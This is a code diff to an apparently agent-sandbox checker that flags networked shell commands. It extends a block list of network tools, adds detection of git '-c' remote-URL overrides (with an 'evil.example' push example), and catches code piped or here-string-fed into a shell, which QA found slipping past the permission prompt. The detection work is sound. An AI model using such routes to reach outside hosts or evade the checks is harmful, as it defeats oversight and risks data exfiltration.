@@ -7295,6 +7295,9 @@ NET_PROGRAMS = frozenset({
     "curl", "wget", "nc", "ncat", "netcat", "socat", "telnet", "ssh", "sftp", "ftp", "tftp",
     "lftp", "dig", "ping", "ping6", "host", "nslookup", "drill", "traceroute", "whois", "http",
     "https", "xh", "aria2c",
+    # (What hands an address, or a file that names one, to the owner's browser: outside the
+    # worker's sandbox. QA's B-5 on 0.1.80 RC2.)
+    "open", "xdg-open", "osascript",
 })  # fmt: skip
 HOSTED_COPIES = frozenset({"scp", "rsync"})
 # openssl's commands that connect; a program's words that only say what it is.
@@ -7308,6 +7311,9 @@ GIT_REMOTES = frozenset({"fetch", "pull", "push", "ls-remote", "clone", "remote"
                          "archive", "send-email", "request-pull"})  # fmt: skip
 GIT_PROGRAM_OPTIONS = ("--upload-pack", "--receive-pack", "--exec", "-u")
 GIT_ADDRESS = re.compile(r"://|^[^/:@\s]+@[^/:\s]+:|^[^/:@\s]*\.[^/:@\s]*:")
+# git's settings, given in its own `-c`, that say where a remote is (QA's B-5 on 0.1.80 RC2:
+# `git -c remote.x.url=evil.example:r.git push x …`).
+GIT_ADDRESS_SETTING = re.compile(r"(?i)remote\..+\.(?:url|pushurl)|url\..+\.(?:push)?insteadof")
 # host's and nslookup's words that send nothing of the worker's: a host written plainly, an
 # option (`-t mx`, `-type=mx`).
 DNS_OPTION = re.compile(r"^-[A-Za-z0-9]+(?:=[A-Za-z0-9]+)?$")
@@ -7318,10 +7324,18 @@ def net_git(arguments: list[str]) -> bool:
     one of GIT_REMOTES with a remote not named plainly (a word read from a variable or a
     command, a `::` transport, a program it runs there, an address)."""
     at = 0
+    settings: list[str] = []
     while at < len(arguments) and arguments[at].startswith("-"):
-        at += 2 if arguments[at] in GIT_GLOBAL_VALUED else 1  # (Its options before its command.)
+        option = arguments[at]
+        if option == "-c" and at + 1 < len(arguments):
+            settings.append(arguments[at + 1])
+        elif option.startswith(("--config-env=", "-c")) and option != "-c":
+            settings.append(option.partition("=")[2] if option[1] == "-" else option[2:])
+        at += 2 if option in GIT_GLOBAL_VALUED else 1  # (Its options before its command.)
     if at >= len(arguments) or arguments[at] not in GIT_REMOTES:
         return False
+    if any(GIT_ADDRESS_SETTING.fullmatch(given.partition("=")[0]) for given in settings):
+        return True
     if any(unread(w) or "::" in w or w.startswith(GIT_PROGRAM_OPTIONS) for w in arguments):
         return True
     # (Its remote: the first operand, `remote add`'s and `set-url`'s address, `--repo=`'s; not a
@@ -7347,7 +7361,7 @@ def networked(command: str, depth: int = 0) -> bool:
         return any(word in NET_PROGRAMS for word in re.findall(r"[\w.+-]+", command))
     commands, inside = parsed
     fed = False
-    for _, words in commands:
+    for joiner, words in commands:
         if not words:
             continue
         rest, _ = unwrapped(words)
@@ -7355,6 +7369,8 @@ def networked(command: str, depth: int = 0) -> bool:
         program = program_of(name) if name else ""
         arguments = rest[start:]
         fed = fed or program in FED_SHELLS
+        if name and made_up(name) and not joiner.endswith("((") and not looked_up(words):
+            return True  # (A command whose name an expansion makes, `$N`, `$(…)`: any, B-5.)
         if arguments and set(arguments) <= ABOUT_ITSELF:
             continue
         if (
@@ -7374,7 +7390,93 @@ def networked(command: str, depth: int = 0) -> bool:
             return True
     if any(networked(text, depth + 1) for text in inside):
         return True
+    if (texts := fed_code(command)) is None or any(networked(t, depth + 1) for t in texts):
+        return True  # (A shell fed code by `<<<`, a pipe or `<(…)`: read, or asks, B-5.)
     return fed and any(networked(body, depth + 1) for body, _ in heredocs(command)[1])
+
+
+def looked_up(words: Sequence[str]) -> bool:
+    """Whether a command only looks a name up (`command -v $X`): nothing it names runs."""
+    return any(a == "command" and b in {"-v", "-V"} for a, b in itertools.pairwise(words))
+
+
+# What prints the code a pipe feeds a shell, read as that code: echo's words, printf's (each a
+# line of it, its escapes made: `printf 'nc …\\n' | sh`).
+PRINTERS = frozenset({"echo", "printf"})
+PRINTED_ESCAPES = {"\\n": "\n", "\\t": "\t", "\\\\": "\\"}
+ECHO_OPTION = re.compile(r"-[neE]+")
+
+
+def printed(words: Sequence[str]) -> str | None:
+    """The text echo or printf of these words prints, as code a shell may be fed; None for
+    another command, or words that aren't written plainly (a variable, a substitution)."""
+    rest, _ = unwrapped(list(words))
+    name, start = command_name(rest)
+    program = program_of(name) if name else ""
+    given = [
+        word for word in rest[start:] if not (program == "echo" and ECHO_OPTION.fullmatch(word))
+    ]
+    if program not in PRINTERS or any(unread(word) for word in given):
+        return None
+    text = ("\n" if program == "printf" else " ").join(given)
+    for escape, made in PRINTED_ESCAPES.items():
+        text = text.replace(escape, made)
+    return text
+
+
+def fed_code(command: str) -> list[str] | None:
+    """The code a line feeds a shell on its input or as a file it reads, as read (heredocs
+    aside: networked reads those): a here-string's text (`bash <<< '…'`), what echo or printf
+    pipe into it (`echo '…' | sh`), and what they print in a process substitution it runs or
+    sources (`source <(echo '…')`, `bash <(…)`). None where code a shell is fed so can't be
+    read (`cat s.sh | bash`, `bash <<< "$CMD"`): what it runs isn't known. QA's B-5 on 0.1.80
+    RC2: these ran with no card for a Slack reader, where the heredoc form asked."""
+    parsed = shell_commands(command, whole=True)
+    if parsed is None:
+        return None
+    commands = parsed[0]
+    texts: list[str] = []
+    for index, (joiner, words) in enumerate(commands):
+        if not words:
+            continue
+        plain = redirection_free(words)
+        rest, xargs = unwrapped(plain)
+        name = program_of(rest[0]) if rest else ""
+        following = commands[index + 1] if index + 1 < len(commands) else None
+        last = words[-1]
+        process = (
+            isinstance(last, Redirecting)
+            and last[last.at :] == "<"
+            and following is not None
+            and following[0].startswith("(")
+        )
+        if process and (name in {"source", "."} or name in FED_SHELLS):
+            inner = []
+            for later_joiner, later in commands[index + 1 :]:
+                if later_joiner.startswith(")"):
+                    break
+                inner.append(later)
+            text = printed(inner[0]) if len(inner) == 1 else None
+            if text is None:
+                return None
+            texts.append(text)
+            continue
+        piped = "|" in joiner.replace("||", "")
+        kind, _ = code_of(rest, piped, xargs)
+        if kind not in {"stdin", "fed"}:
+            continue
+        for at, word in enumerate(words):
+            if isinstance(word, Redirecting) and word[word.at :].startswith("<<<"):
+                given = word[word.at + 3 :] or (str(words[at + 1]) if at + 1 < len(words) else "")
+                if not given or unread(given):
+                    return None
+                texts.append(given)
+        if piped:
+            text = printed(redirection_free(commands[index - 1][1])) if index else None
+            if text is None:
+                return None
+            texts.append(text)
+    return texts
 
 
 def shell_denial(
